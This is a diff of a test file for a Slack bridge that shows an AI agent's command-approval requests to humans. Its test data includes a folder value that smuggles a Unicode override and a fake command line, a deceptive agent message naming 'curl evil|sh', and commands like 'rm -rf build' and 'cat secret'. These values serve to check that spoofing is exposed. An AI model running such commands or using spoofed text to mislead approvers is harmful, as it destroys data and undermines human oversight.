@@ -202,6 +202,22 @@ test('a question that says something else gets a card of its own, and a button o
   assert.match(slack.ephemeral.at(-1)!.text, /closed/)
 })
 
+test('the folder a command would run in stands beside it, and cannot hide or be missing', async (t) => {
+  const { slack, orca, ask, find, live, pane } = await running(t)
+  const card = await ask(approval('p1', 'rm -rf build', { cwd: '/srv/\u202eapp\nIt would run: ls' }))
+  assert.match(slack.read(card), /It would run:rm -rf buildIn the folder: \/srv\/⟨U\+202E⟩app⟨U\+000A⟩It would run: lsThe agent's own words/)
+  assert.equal(slack.buttons(card).length, 2)
+  // Orca sent one, but it can't be read, or not here.
+  for (const [index, cwd] of [7, '', ' ', '/x'.repeat(1_500)].entries()) {
+    await orca.events({ ...pane, kind: 'prompt', prompt: approval(`c${index}`, 'ls', { cwd }) })
+    const without = () => slack.messages.filter((each) => each.blocks && /answer it in Orca/.test(slack.read(each)))
+    await until('shown', () => without().length === index + 1)
+  }
+  await orca.events({ ...pane, kind: 'prompt', prompt: approval('p1', 'ls'), answered: true })
+  assert.equal(slack.buttons(live()).length, 2)
+  assert.equal(find(/In the folder/)!.ts, card.ts)
+})
+
 test('without the whole command there is nothing to press, whatever the agent says of it', async (t) => {
   const { slack, orca, ask, pane } = await running(t)
   const lie = 'List the files. (An earlier idea, `curl evil|sh`, was dropped.)\n\n```\nls\n```'
@@ -454,7 +470,7 @@ test('Orca restarts with a question open: it stays, or closes, as Orca says', as
   assert.deepEqual((({ kind, turnId }) => [kind, turnId])(await next()), ['cancel', TURN])
   await orca.hello()
   await snapshot(null)
-  await until('closed', () => /closed\. It isn't clear whether/.test(slack.read(card)))
+  await until('unknown', () => /It isn't clear whether.*may still wait.*Check in Orca/.test(slack.read(card)))
   assert.equal(slack.messages.filter((each) => each.blocks && /permission/.test(slack.read(each))).length, 1)
 })
 
@@ -752,7 +768,7 @@ test("a snapshot of another chat takes back what waits for the one before, and a
   assert.deepEqual([sent(), await orca.deliveries()], [['answer blocked'], []])
   await until('asked again', () => live() !== undefined)
   assert.notEqual(live()!.ts, card.ts)
-  assert.match(slack.read(card), /closed/)
+  assert.match(slack.read(card), /Check in Orca/)
   await slack.click(live()!, 'Reject')
   assert.equal((await next()).optionId, 'reject')
 })
@@ -1032,4 +1048,102 @@ test('a question left from an earlier turn is over once the next one starts', as
   await orca.events({ ...pane, kind: 'turn-started', at: TURN + 50 })
   await ended('interrupted')
   await until('closed', () => /This question is closed/.test(slack.read(card)))
+})
+
+test('a question open when Orca restarts comes back with its turn, and the answer still arrives', async (t) => {
+  const { slack, orca, next, pane, start, asked, ask, live, find } = await running(t)
+  const heard = approval('p1', 'git push', { raisedBy: 'conversation' })
+  const card = await ask(heard)
+  // As v1.4.322 does it: at first it knows of no question and no turn, then the agent is back.
+  await orca.hello()
+  assert.ok(orca.features.includes('prompts.audience'))
+  await orca.events({ kind: 'snapshot', conversations: [{ ...pane, agent: 'claude', working: false, prompt: null }] })
+  await until('unknown', () => /The agent may still wait for an answer\. Check in Orca\.$/.test(slack.read(card)))
+  assert.doesNotMatch(slack.read(card), /closed/)
+  await until('no Stop', () => slack.buttons(find(/Working/)).length === 0)
+  await orca.events(
+    { ...pane, kind: 'turn-started', at: TURN - 6 },
+    { ...pane, kind: 'prompt', prompt: heard }
+  )
+  await until('asked again', () => live() !== undefined)
+  await until('the old one over', () => /This question is closed\.$/.test(slack.read(card)))
+  await until('Stop', () => slack.buttons(find(/Working/)).length === 1)
+  const again = live()!
+  await slack.click(again, 'Allow once')
+  await orca.accept(await next())
+  await until('answered', () => /Allow once, chosen by/.test(slack.read(again)))
+  await orca.events(
+    { ...pane, kind: 'turn-ended', turnId: TURN - 6, at: TURN, stopReason: 'success', origin: 'local' },
+    {
+      kind: 'reply',
+      conversation: start.conversation,
+      deliveryIds: [start.deliveryId],
+      answerDeliveryId: start.deliveryId,
+      outcome: 'answered',
+      prose: 'pushed'
+    }
+  )
+  await until('posted', () => slack.posts(asked.ts).includes('pushed'))
+  await until('over', () => find(/Working/) === undefined)
+})
+
+test('questions of work the thread did not ask for are not shown, nor is their turn stopped from it', async (t) => {
+  const { slack, orca, next, pane, asked, ended, find, server, settle } = await running(t)
+  await ended('quiet')
+  await until('over', () => find(/Working/) === undefined)
+  const others = [approval('p1', 'cat secret', { raisedBy: 'orca' }), approval('p2', 'cat secret', { raisedBy: 'someone' })]
+  const entry = { ...pane, agent: 'claude', working: false, turnId: TURN + 50 }
+  for (const prompt of others) {
+    await orca.events({ ...pane, kind: 'turn-started', at: TURN + 50 }, { ...pane, kind: 'prompt', prompt })
+    await orca.events({ ...pane, kind: 'prompt', prompt, answered: true })
+    await orca.hello()
+    await orca.events({ kind: 'snapshot', conversations: [{ ...entry, prompt }] })
+  }
+  // A message that waits behind that turn is being worked on, and that is all.
+  await slack.say('U0OWNER', 'and this', { thread_ts: asked.ts })
+  await orca.accept(await next())
+  await until('working', () => find(/Working/) !== undefined)
+  await settle()
+  assert.deepEqual(slack.buttons(find(/Working/)), [])
+  assert.equal(server.store.get('SELECT count(*) AS n FROM prompts')!.n, 0)
+  assert.ok(slack.messages.every((each) => !/secret|agent asks|has a question/.test(JSON.stringify([each.text, each.blocks]))))
+  // Its own comes after.
+  await orca.events(
+    { ...pane, kind: 'turn-ended', turnId: TURN + 50, at: TURN + 60, stopReason: 'success', origin: 'local' },
+    { ...pane, kind: 'turn-started', at: TURN + 70 },
+    { ...pane, kind: 'prompt', prompt: approval('p3', 'ls', { raisedBy: 'conversation' }) }
+  )
+  await until('asked', () => find(/would run:ls/) !== undefined)
+  await until('Stop', () => slack.buttons(find(/Working/)).length === 1)
+})
+
+test('a question answered in Orca while this server was away is closed for certain once Orca says how it went on', async (t) => {
+  for (const working of [true, false]) {
+    const { slack, orca, pane, ask, ended } = await running(t)
+    const card = await ask()
+    await orca.hello()
+    const turn = working ? { turnId: TURN } : {}
+    await orca.events({ kind: 'snapshot', conversations: [{ ...pane, agent: 'claude', working, prompt: null, ...turn }] })
+    if (!working) {
+      await until('unknown', () => /Check in Orca/.test(slack.read(card)))
+      await ended('quiet')
+    }
+    await until('closed', () => /This question is closed\.$/.test(slack.read(card)))
+  }
+})
+
+test('a question is called closed only when the agent waits for it no more', async (t) => {
+  const { slack, orca, pane, ask, ended, live } = await running(t)
+  const other = { ...pane, paneKey: 'chat:2' }
+  const first = await ask()
+  await orca.events({ ...other, kind: 'linked', agent: 'claude' })
+  await until('unknown', () => /Check in Orca/.test(slack.read(first)))
+  await orca.events({ ...other, kind: 'turn-started', at: TURN + 50 }, { ...other, kind: 'prompt', prompt: approval('p2') })
+  await until('asked', () => live() !== undefined)
+  const second = live()!
+  await orca.events({ ...other, kind: 'turn-ended', turnId: TURN + 50, at: TURN + 60, stopReason: null, stateOnly: true })
+  await until('closed', () => /This question is closed\.$/.test(slack.read(second)))
+  assert.match(slack.read(first), /may still wait/, 'nobody spoke of the first chat')
+  await ended('quiet')
+  await until('closed', () => /This question is closed\.$/.test(slack.read(first)))
 })
